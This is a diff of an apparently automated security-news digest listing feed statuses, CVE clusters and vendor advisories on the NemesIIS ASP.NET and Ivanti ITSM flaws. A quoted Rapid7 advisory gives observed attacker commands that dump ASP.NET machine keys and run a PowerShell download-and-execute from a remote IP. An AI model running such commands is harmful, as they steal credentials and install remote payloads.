-- **Reddit r/netsec** (reddit_practitioner_osint)
-  - URL: https://www.reddit.com/r/netsec/.rss
+- **Troy Hunt** (practitioner_analysis)
+  - URL: https://www.troyhunt.com/rss/
   - Status: ok
-  - Item count: 0
-  - In window count: 0
-- **NK PRO** (policy_strategy_geopolitics)
-  - URL: https://www.nknews.org/pro/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 5
-- **Schneier on Security** (practitioner_analysis)
-  - URL: https://www.schneier.com/feed/atom/
-  - Status: ok
-  - Item count: 10
-  - In window count: 7
-- **Krebs on Security** (practitioner_analysis)
-  - URL: https://krebsonsecurity.com/feed/
-  - Status: ok
-  - Item count: 10
+  - Item count: 15
   - In window count: 1
-- **Reddit r/blueteamsec** (reddit_practitioner_osint)
-  - URL: https://www.reddit.com/r/blueteamsec/.rss
-  - Status: ok
-  - Item count: 0
-  - In window count: 0
-- **Reddit r/sysadmin** (reddit_practitioner_osint)
-  - URL: https://www.reddit.com/r/sysadmin/.rss
-  - Status: ok
-  - Item count: 0
-  - In window count: 0
-- **Reddit r/msp** (reddit_practitioner_osint)
-  - URL: https://www.reddit.com/r/msp/.rss
-  - Status: ok
-  - Item count: 0
-  - In window count: 0
 - **Reddit r/cybersecurity** (reddit_practitioner_osint)
   - URL: https://www.reddit.com/r/cybersecurity/.rss
   - Status: ok
   - Item count: 0
   - In window count: 0
-- **Reddit r/netsecstudents** (reddit_practitioner_osint)
-  - URL: https://www.reddit.com/r/netsecstudents/.rss
+- **Reddit r/netsec** (reddit_practitioner_osint)
+  - URL: https://www.reddit.com/r/netsec/.rss
+  - Status: ok
+  - Item count: 0
+  - In window count: 0
+- **Reddit r/blueteamsec** (reddit_practitioner_osint)
+  - URL: https://www.reddit.com/r/blueteamsec/.rss
+  - Status: ok
+  - Item count: 0
+  - In window count: 0
+- **Schneier on Security** (practitioner_analysis)
+  - URL: https://www.schneier.com/feed/atom/
+  - Status: ok
+  - Item count: 10
+  - In window count: 7
+- **Reddit r/msp** (reddit_practitioner_osint)
+  - URL: https://www.reddit.com/r/msp/.rss
   - Status: ok
   - Item count: 0
   - In window count: 0
@@ -825,21 +810,36 @@
   - Status: ok
   - Item count: 0
   - In window count: 0
-- **SupplyChainAttack** (software_supply_chain)
-  - URL: https://supplychainattack.org/feed.xml
-  - Status: parse_error
+- **Reddit r/sysadmin** (reddit_practitioner_osint)
+  - URL: https://www.reddit.com/r/sysadmin/.rss
+  - Status: ok
   - Item count: 0
   - In window count: 0
-- **Troy Hunt** (practitioner_analysis)
-  - URL: https://www.troyhunt.com/rss/
+- **Reddit r/netsecstudents** (reddit_practitioner_osint)
+  - URL: https://www.reddit.com/r/netsecstudents/.rss
   - Status: ok
-  - Item count: 15
-  - In window count: 1
+  - Item count: 0
+  - In window count: 0
+- **NK PRO** (policy_strategy_geopolitics)
+  - URL: https://www.nknews.org/pro/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 5
 - **Graham Cluley** (practitioner_analysis)
   - URL: https://grahamcluley.com/feed/
   - Status: ok
   - Item count: 20
   - In window count: 5
+- **SupplyChainAttack** (software_supply_chain)
+  - URL: https://supplychainattack.org/feed.xml
+  - Status: parse_error
+  - Item count: 0
+  - In window count: 0
+- **Krebs on Security** (practitioner_analysis)
+  - URL: https://krebsonsecurity.com/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 1
 - **Virus Bulletin** (practitioner_analysis)
   - URL: https://www.virusbulletin.com/rss
   - Status: ok
@@ -850,16 +850,16 @@
   - Status: parse_error
   - Item count: 0
   - In window count: 0
-- **Cyren** (vendor_research_secondary)
-  - URL: https://www.cyren.com/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 10
 - **JFrog** (software_supply_chain)
   - URL: https://research.jfrog.com/rss.xml
   - Status: ok
   - Item count: 9
   - In window count: 0
+- **Cyren** (vendor_research_secondary)
+  - URL: https://www.cyren.com/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 10
 - **Barracuda** (vendor_research_secondary)
   - URL: https://blog.barracuda.com/feed
   - Status: ok
@@ -870,16 +870,16 @@
   - Status: ok
   - Item count: 10
   - In window count: 5
-- **Brandefense** (vendor_research_secondary)
-  - URL: https://brandefense.io/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 10
 - **tl;dr sec** (practitioner_analysis)
   - URL: https://tldrsec.com/feed.xml
   - Status: ok
   - Item count: 20
   - In window count: 1
+- **Brandefense** (vendor_research_secondary)
+  - URL: https://brandefense.io/feed/
+  - Status: ok
+  - Item count: 10
+  - In window count: 10
 - **BforeAI** (vendor_research_secondary)
   - URL: https://bfore.ai/feed/
   - Status: ok
@@ -890,6 +890,11 @@
   - Status: ok
   - Item count: 100
   - In window count: 11
+- **Risky Business News** (practitioner_analysis)
+  - URL: https://risky.biz/feeds/risky-business-news/
+  - Status: ok
+  - Item count: 100
+  - In window count: 5
 - **SecurityScorecard** (vendor_research_secondary)
   - URL: https://securityscorecard.com/feed/
   - Status: ok
@@ -900,36 +905,31 @@
   - Status: parse_error
   - Item count: 0
   - In window count: 0
-- **Risky Business News** (practitioner_analysis)
-  - URL: https://risky.biz/feeds/risky-business-news/
-  - Status: ok
-  - Item count: 100
-  - In window count: 5
-- **StepSecurity** (software_supply_chain)
-  - URL: https://www.stepsecurity.io/blog/rss.xml
-  - Status: ok
-  - Item count: 100
-  - In window count: 12
 - **BushidoToken** (practitioner_analysis)
   - URL: https://blog.bushidotoken.net/feeds/posts/default?alt=rss
   - Status: ok
   - Item count: 25
   - In window count: 1
+- **StepSecurity** (software_supply_chain)
+  - URL: https://www.stepsecurity.io/blog/rss.xml
+  - Status: ok
+  - Item count: 100
+  - In window count: 12
 - **Netskope** (vendor_research_secondary)
   - URL: https://www.netskope.com/feed
   - Status: ok
   - Item count: 20
+  - In window count: 3
+- **ThreatMon** (vendor_research_secondary)
+  - URL: https://threatmon.io/feed/
+  - Status: ok
+  - Item count: 10
   - In window count: 3
 - **Seqrite** (vendor_research_secondary)
   - URL: https://www.seqrite.com/blog/feed/
   - Status: ok
   - Item count: 10
   - In window count: 0
-- **ThreatMon** (vendor_research_secondary)
-  - URL: https://threatmon.io/feed/
-  - Status: ok
-  - Item count: 10
-  - In window count: 3
 - **Elastic Security Labs** (detection_response_operations)
   - URL: https://www.elastic.co/security-labs/rss/feed.xml
   - Status: ok
@@ -1146,13 +1146,13 @@
   - https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-06
   - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
 
-### CVE-2026-121810 exploitation activity
-- Anchor signal: CVE-2026-121810
-- Theme key: cve-2026-121810
+### CVE-2026-123007 exploitation activity
+- Anchor signal: CVE-2026-123007
+- Theme key: cve-2026-123007
 - Cluster count: 2
 - Article count: 6
 - Cohesion: 0.325
-- Shared strong signals: CVE-2026-121810
+- Shared strong signals: CVE-2026-123007
 - Member CVEs: (none)
 - Also targets: (none)
 - Dominant features:
@@ -1203,13 +1203,13 @@
   - https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-06
   - https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-nginx-nov-2026-e8jska2s?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20nginx%20Affecting%20Cisco%20Products:%20November%202026%26vs_k=1
 
-### CVE-2026-123007 exploitation activity
-- Anchor signal: CVE-2026-123007
-- Theme key: cve-2026-123007
+### CVE-2026-121810 exploitation activity
+- Anchor signal: CVE-2026-121810
+- Theme key: cve-2026-121810
 - Cluster count: 2
 - Article count: 6
 - Cohesion: 0.325
-- Shared strong signals: CVE-2026-123007
+- Shared strong signals: CVE-2026-121810
 - Member CVEs: (none)
 - Also targets: (none)
 - Dominant features:
@@ -1225,7 +1225,8 @@
 ## Forward signals
 
 ### Novelty
-- Novel cves: 0
+- Novel cves: 1
+  - CVE-2026-12744 (first seen via BleepingComputer at 2026-12-09T10:50:25+00:00, cluster 341f3e3d59)
 - Novel actors: 0
 - Novel products: 0
 
@@ -1286,8 +1287,8 @@
 - cve_ids: CVE-2026-129243 (weeks observed: 3, cluster 3edf338593)
 - cve_ids: CVE-2026-132165 (weeks observed: 3, cluster 3edf338593)
 - cve_ids: CVE-2026-136716 (weeks observed: 3, cluster 3edf338593)
-- cve_ids: CVE-2026-111357 (weeks observed: 3, cluster 341f3e3d59)
 - cve_ids: CVE-2026-129448 (weeks observed: 3, cluster 25779ecf76)
+- cve_ids: CVE-2026-90436 (weeks observed: 3, cluster 25779ecf76)
 
 ### Tier inversion (10)
 - **IIS2Bleed: Windows HTTP.sys Flaw Chains Memory Leak Into Unauthenticated RCE on IIS Servers**
@@ -1556,13 +1557,13 @@ A high-severity vulnerability (CVE-2026-145705, CVSS 7.5 information disclosure 
 #### Summary
 
 ```
-Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publi
+Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states t
 ```
 
 #### Full body
 
 ```
-Emergent Threat Response NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Rapid7 Dec 9, 2026 | Last updated on Dec 9, 2026 | 7 min read NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Table of contents NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Table of contents Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publication, but assesses future exploitation as more likely. On December 9, GreyNoise reported in-the-wild exploitation, while Previdian and watchTowr reported exploitation attempts. Searchlight Cyber released its full technical analysis after GreyNoise's observation and VulnCheck's publication of proof-of-concept (PoC) material . According to Microsoft , specially crafted characters in a request path can escape compiler directives in source generated during ASP.NET dynamic compilation, enabling unauthenticated remote code execution against vulnerable systems. Given the critical severity, unauthenticated network attack vector, public technical details, and reported exploitation, Rapid7 recommends applying Microsoft’s security updates on an emergency basis, outside of normal patch cycles, and investigating affected internet-facing systems for signs of compromise. Rapid7 observed exploitation At all impacted customers, Rapid7 observed the execution of enumeration commands to confirmation exploitation: cmd /c whoami&echo RCE:&set /a <8 digits>-1 cmd /c echo NEMESIIS-RCE:<token>-<HOST>$&whoami Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch. Rapid7 observed activity after the execution of the original enumeration commands wherein a request was sent to the target endpoint which was responsible for the enumeration and collection of ASP.NET machine keys, see sample command line below: C:\Windows\System32\cmd.exe /c (echo NEMESIIStzfn900&findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework64\v4.0.30319\Config\*.config&echo NEMESIIStzfn901&findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework\v4.0.30319\Config\*.config&echo NEMESIIStzfn902&whoami /user&echo NEMESIIStzfn903&reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s) > C:\WINDOWS\TEMP\o_yvsho6.txt 2>&1 The output file was retrieved and confirmed to hold data such as the SID of the compromised entity, along with the full AutoGenKeyV4 Machine key, which could be used for further exploitation/persistence within the target network. findstr /s /i /c:machineKey C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\*.config reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s C:\Windows\TEMP\o_<6 chars>.txt Cobalt Strike deployment In some environments, Rapid7 observed the threat actor execute PowerShell to initiate a connection to a remote server: (IEX ((new-object net.webclient).downloadstring('hxxp[://]38.33.137.165:30858/Wmdrb')) Rapid7 acquired the script and
+Emergent Threat Response NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Rapid7 Dec 9, 2026 | Last updated on Dec 9, 2026 | 7 min read NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Table of contents NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Table of contents Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publication, but assesses future exploitation as more likely. On December 9, GreyNoise reported in-the-wild exploitation, while Previdian and watchTowr reported exploitation attempts. Searchlight Cyber released its full technical analysis after GreyNoise's observation and VulnCheck's publication of proof-of-concept (PoC) material . According to Microsoft , specially crafted characters in a request path can escape compiler directives in source generated during ASP.NET dynamic compilation, enabling unauthenticated remote code execution against vulnerable systems. Given the critical severity, unauthenticated network attack vector, public technical details, and reported exploitation, Rapid7 recommends applying Microsoft’s security updates on an emergency basis, outside of normal patch cycles, and investigating affected internet-facing systems for signs of compromise. Rapid7 observed exploitation At all impacted customers, Rapid7 observed the execution of enumeration commands to confirmation exploitation: cmd /c whoami&echo RCE:&set /a <8 digits>-1 cmd /c echo NEMESIIS-RCE:<token>-<HOST>$&whoami Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch. Rapid7 observed activity after the execution of the original enumeration commands wherein a request was sent to the target endpoint which was responsible for the enumeration and collection of ASP.NET machine keys, see sample command line below: C:\Windows\System32\cmd.exe /c (echo NEMESIIStzfn900&findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework64\v4.0.30319\Config\*.config&echo NEMESIIStzfn901&findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework\v4.0.30319\Config\*.config&echo NEMESIIStzfn902&whoami /user&echo NEMESIIStzfn903&reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s) > C:\WINDOWS\TEMP\o_yvsho6.txt 2>&1 The output file was retrieved and confirmed to hold data such as the SID of the compromised entity, along with the full AutoGenKeyV4 Machine key, which could be used for further exploitation/persistence within the target network. findstr /s /i /c:machineKey C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\*.config reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s C:\Windows\TEMP\o_<6 chars>.txt Cobalt Strike deployment In some environments, Rapid7 observed the threat actor execute PowerShell to initiate a connection to a remote server: (IEX ((new-object net.webclient).downloadstring('hxxp[://]3
 ```
 
 #### Corroborating sources (11)
@@ -1571,7 +1572,7 @@ Emergent Threat Response NemesIIS (CVE-2026-142748): Critical Unauthenticated Re
   - Title: NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework
   - Published: 2026-12-09T10:44:57+00:00
   - Link: https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework
-  - Summary: Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publi
+  - Summary: Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states t
 - **GBHackers** (cyber_news_breach_reporting)
   - Title: Critical Microsoft IIS NemesIIS Vulnerability Actively Exploited in the Wild
   - Published: 2026-12-09T12:28:49+00:00
@@ -2121,24 +2122,24 @@ Home Breaking News Hacking Security Microsoft December Patch Tuesday fixes 1,329
 - Published: 2026-12-09T10:50:25+00:00
 - Link: https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/
 - Fetch status: ok
-- Member count: 5
-- Corroborating source count: 4
+- Member count: 6
+- Corroborating source count: 5
 - Strong signals: Ivanti
 
 #### Cluster taxonomy (union across members)
 - threat_categories: active_exploitation, ransomware_extortion, zero_day
 - affected_industries: manufacturing_industrial
-- affected_products: Drupal, Ivanti, WordPress
-- cve_ids: CVE-2026-111357, CVE-2026-126124, CVE-2026-126125, CVE-2026-126126, CVE-2026-126127
+- affected_products: Ivanti
+- cve_ids: CVE-2026-126124, CVE-2026-126125, CVE-2026-126126, CVE-2026-126127, CVE-2026-12744
 - urgency_signals: actively_exploited, critical_cvss, no_patch_yet, preauth_unauth, zero_day
 - content_type: news_report, vulnerability_disclosure
-- confidence_tier: tier_1_government, tier_4_news
+- confidence_tier: tier_1_government, tier_4_news, tier_5_chatter
 
 #### Primary article taxonomy
 - threat_categories: ransomware_extortion, zero_day, active_exploitation
 - affected_industries: manufacturing_industrial
-- affected_products: Ivanti, Drupal, WordPress
-- cve_ids: CVE-2026-126124, CVE-2026-126125, CVE-2026-126126, CVE-2026-126127, CVE-2026-111357
+- affected_products: Ivanti
+- cve_ids: CVE-2026-126124, CVE-2026-126125, CVE-2026-126126, CVE-2026-126127, CVE-2026-12744
 - urgency_signals: actively_exploited, zero_day, preauth_unauth, no_patch_yet
 - content_type: news_report
 - confidence_tier: tier_4_news
@@ -2152,10 +2153,10 @@ Home Breaking News Hacking Security Microsoft December Patch Tuesday fixes 1,329
 #### Full body
 
 ```
-Ivanti warns of max-severity ITSM remote code execution flaw By Sergiu Gatlan December 9, 2026 05:50 AM 0 ​Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. Ivanti IT Service Management (officially branded as Ivanti Neurons for ITSM) is an enterprise cloud and on-premises platform that helps organizations manage service delivery, IT support, and internal operations. The vulnerability (tracked as CVE-2026-126124 ) stems from a deserialization of untrusted data weakness that unauthenticated threat actors can exploit in low-complexity attacks. Ivanti also addressed three high-severity SQL injection security issues (CVE-2026-126125, CVE-2026-126126, and CVE-2026-126127) that can be exploited by remote attackers with low privileges to execute arbitrary SQL statements. The company has not detected evidence that these flaws were exploited in the wild before patching and said that it already patched cloud ITSM instances in November. "Ivanti has released updates for Ivanti IT Service Management which addresses one critical severity and three high severity vulnerabilities. We are not aware of any customers being exploited by these vulnerabilities at the time of disclosure," it noted in a Tuesday advisory . "No action is required for customers using Ivanti IT Service Management cloud services, which have been updated as of November 8, 2026." Product Name Affected Versions Resolved Versions Ivanti IT Service Management 2026.3 2026.3.1.3 Ivanti IT Service Management (On-Prem) 2025.3 2025.4 2026.1 2026.2 2025.3 Nov 2026 Security Patch 2025.4 Nov 2026 Security Patch 2026.1 Nov 2026 Security Patch 2026.2 Nov 2026 Security Patch While these vulnerabilities are not yet being abused in the wild, multiple other Ivanti security flaws have been exploited in zero-day attacks targeting the company's VPN appliances and ICS, IPS, and ZTA gateways . Ivanti has also patched several Connect Secure zero-days exploited in the wild in recent years , some of which attackers chained together in widespread attacks to deploy malware . Most recently, in November, it addressed two Connect Secure (ICS) remote access gateway flaws (CVE-2026-111357 and CVE-2026-118527) that have been chained in zero-day attacks since at least October. The US Cybersecurity and Infrastructure Security Agency (CISA) has flagged 38 Ivanti vulnerabilities as actively exploited since November 2021, including 12 that have also been abused in ransomware attacks. Ivanti has over 3,000 employees and says that more than 40,000 customers use its IT asset management solutions worldwide. 3,000 AI builds later, ask us anything On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way. Bring your questions and get candid insights! Register and ask your question Related Articles: Critical vBulletin flaw lets attackers run commands without logging in Hackers exploit critical WordPress WP Rocket flaw to breach sites Drupal warns of new site takeover flaw exploited in attacks Hackers now exploit critical Drupal RCE flaw to hijack sites Drupal patches critical RCE flaw, warns exploits may surface quickly
+Ivanti warns of max-severity ITSM remote code execution flaw By Sergiu Gatlan December 9, 2026 05:50 AM 0 Article updated with information about detected exploitation attempts targeting Ivanti ITSM. Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems. A day later, researchers detected exploitation targeting Ivanti ITSM, although it is unclear whether the attackers are targeting the newly disclosed vulnerability. Ivanti IT Service Management (officially branded as Ivanti Neurons for ITSM) is an enterprise cloud and on-premises platform that helps organizations manage service delivery, IT support, and internal operations. The vulnerability (tracked as CVE-2026-126124 ) stems from a deserialization of untrusted data weakness that unauthenticated threat actors can exploit in low-complexity attacks. Ivanti also addressed three high-severity SQL injection security issues (CVE-2026-126125, CVE-2026-126126, and CVE-2026-126127) that can be exploited by remote attackers with low privileges to execute arbitrary SQL statements. At the time of disclosure, the company said it was unaware of any exploitation of these vulnerabilities and that it had already patched cloud ITSM instances in November. "Ivanti has released updates for Ivanti IT Service Management which addresses one critical severity and three high severity vulnerabilities. We are not aware of any customers being exploited by these vulnerabilities at the time of disclosure," it noted in a Tuesday advisory . "No action is required for customers using Ivanti IT Service Management cloud services, which have been updated as of November 8, 2026." Product Name Affected Versions Resolved Versions Ivanti IT Service Management 2026.3 2026.3.1.3 Ivanti IT Service Management (On-Prem) 2025.3 2025.3 Nov 2026 Security Patch 2025.4 2025.4 Nov 2026 Security Patch 2026.1 2026.1 Nov 2026 Security Patch 2026.2 2026.2 Nov 2026 Security Patch On Wednesday, cybersecurity company Previdian reported that it had detected attempted exploitation targeting an Ivanti ITSM honeypot, just one day after Ivanti disclosed the maximum-severity vulnerability. The malicious HTTP POST request contained a .NET deserialization payload designed to execute Windows commands using PowerShell and initiate an outbound HTTP connection to verify successful remote code execution. While the activity may be targeting CVE-2026-126124, Previdian is also investigating whether the attackers are attempting to exploit two other critical unauthenticated remote code execution vulnerabilities (CVE-2026-12744 and CVE-2026-12745) disclosed in September. "While we haven't yet established which Ivanti vulnerability is being targeted, we've captured clear exploitation intent. We are currently waiting on Ivanti for clarification," Previdian founder and CEO Ryan Dewhurst told BleepingComputer. Previdian recommends that organizations prioritize installing the latest Ivanti ITSM security updates and investigate unexpected command execution, suspicious outbound HTTP connections, and application logs containing deserialization errors or suspicious JSON requests. Multiple other Ivanti security flaws have been exploited in zero-day attacks targeting the company's VPN appliances and ICS, IPS, and ZTA gateways . Ivanti has also patched several Connect Secure zero-days exploited in the wild in recent years, some of which attackers chained together in widespread attacks to deploy malware . Most recently, in November, it addressed two Connect Secure (ICS) remote access gateway flaws (CVE-2026-111357 and CVE-2026-118527) that have been chained in zero-day attacks since at least October. The US Cybersecurity and Infrastructure Security Agency (CISA) has flagged 38 Ivanti vulnerabilities as actively exploited since November 2021, including 12 that have also been abused in ransomware attacks. Ivanti has over 3,000 employees and says that more than 40
 ```
 
-#### Corroborating sources (4)
+#### Corroborating sources (5)
 
 - **BleepingComputer** (cyber_news_breach_reporting)
   - Title: Ivanti warns of max-severity ITSM remote code execution flaw
@@ -2166,6 +2167,11 @@ Ivanti warns of max-severity ITSM remote code execution flaw By Sergiu Gatlan De
   - Title: Ivanti security advisory (AV26-1242)
   - Published: 2026-12-08T19:06:37+00:00
   - Link: https://cyber.gc.ca/en/alerts-advisories/ivanti-security-advisory-av26-1242
+- **Brandefense** (vendor_research_secondary)
+  - Title: Ivanti December Fixes: ITSM RCE and vTM Admin Bypass
+  - Published: 2026-12-09T17:19:44+00:00
+  - Link: https://brandefense.io/security-news/ivanti-december-2026-security-update/
+  - Summary: Ivanti fixed critical flaws in ITSM and vTM. Compare branch-specific patches with vTM 22.9R7, then verify access and running builds.
 - **SecurityWeek** (cyber_news_breach_reporting)
   - Title: Hackers Target Ivanti ITSM a Day After Max-Severity Flaw Comes to Light
   - Published: 2026-12-09T14:23:45+00:00
@@ -2553,7 +2559,7 @@ CrowdStrike tracked three LLM-driven intrusions through an unpatched Apereo CAS 
 #### Full body
 
 ```
-Blog Featured CrowdStrike Named a Market Shaper in the Gartner® Emerging Market Quadrant for AI TRiSM Services as of November 2026 Dec 09, 2026 CrowdStrike Partners with CMU's CyLab to Advance the Science of Autonomous Cyber Defense Dec 08, 2026 CrowdStrike Advances Open Standards for AI Agent Security Dec 08, 2026 December 2026 Patch Tuesday: 1,314 CVEs Include Four Zero-Days, 105 Critical Vulnerabilities Dec 08, 2026 Recent CrowdStrike Named a Market Shaper in the Gartner® Emerging Market Quadrant for AI TRiSM Services as of November 2026 Dec 09, 2026 CrowdStrike Partners with CMU's CyLab to Advance the Science of Autonomous Cyber Defense Dec 08, 2026 CrowdStrike Advances Open Standards for AI Agent Security Dec 08, 2026 December 2026 Patch Tuesday: 1,314 CVEs Include Four Zero-Days, 105 Critical Vulnerabilities Dec 08, 2026 Video Video Highlights the 4 Key Steps to Successful Incident Response Dec 02, 2019 Helping Non-Security Stakeholders Understand ATT&CK in 10 Minutes or Less [VIDEO] Feb 21, 2019 Analyzing Targeted Intrusions Through the ATT&CK Framework Lens [VIDEO] Jan 22, 2019 Qatar’s Commercial Bank Chooses CrowdStrike Falcon®: A Partnership Based on Trust [VIDEO] Aug 20, 2018 Category Agentic SOC Agentic SOC CrowdStrike Extends the Agentic SOC to Detect and Stop Agent Insider Threats 11/04/26 What Makes a Good Security Agent? 5 Lessons from the AgentWorks Hackathon 11/02/26 CrowdStrike Delivers the Next Evolution of the Agentic SOC 09/02/26 Teaching AI to Reason Through Detection Triage 08/17/26 Cloud & Application Security Cloud & Application Security Beyond the Container: Securing Kubernetes from Audit Logs to Runtime 12/03/26 CrowdStrike Secures AI Agents and the AWS Workloads Behind Them 12/01/26 At AWS re:Invent, CrowdStrike Connects Build to Runtime to Secure the Cloud AI Runs On 11/30/26 New Falcon Cloud Security Innovations Secure the Cloud AI Runs On 11/04/26 Threat Hunting & Intel Threat Hunting & Intel LLM-Assisted Campaign Against Apereo CAS Demonstrates Iterative AI Capabilities 12/07/26 How Adversaries Are Turning the Vulnerability Ecosystem Against Defenders 11/05/26 CrowdStrike Introduces Agentic Adversary Emulation to Counter AI-Enabled Adversaries 11/04/26 CrowdStrike Expands Falcon Adversary OverWatch Threat Hunting Across AI and Google Cloud 10/30/26 Endpoint Security & XDR Endpoint Security & XDR Preparing for Post-Quantum Cryptography: What Enterprises Can Do Today 12/03/26 CrowdStrike Named a Leader in the 2026 Frost Radar™ for Endpoint Security 12/03/26 How Session Token Theft Works and How CrowdStrike Stops It 12/01/26 Reprioritizing Automated Leads with CrowdStrike 